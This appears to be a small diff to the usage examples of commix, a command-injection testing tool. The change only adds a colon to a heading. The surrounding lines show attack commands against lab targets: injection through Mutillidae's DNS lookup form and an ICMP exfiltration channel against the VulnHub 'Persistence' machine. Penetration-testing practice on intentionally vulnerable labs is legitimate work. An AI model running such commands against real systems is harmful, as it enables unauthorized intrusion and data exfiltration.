@@ -10,7 +10,7 @@
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.46/mutillidae/index.php?popUpNotificationCode=SL5&page=dns-lookup.php" --data="target_host=127.0.0.1" --headers="Accept-Language:fr\nETag:123\n" --proxy="127.0.0.1:8081"`
 
-#### 4. Exploiting [Persistence](https://www.vulnhub.com/entry/persistence-1,103/) 
+#### 4. Exploiting [Persistence](https://www.vulnhub.com/entry/persistence-1,103/):
 1. Using ICMP exfiltration technique:
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.8/debug.php" --data="addr=127.0.0.1" --icmp-exfil="ip_src=192.168.178.5,ip_dst=192.168.178.8"`
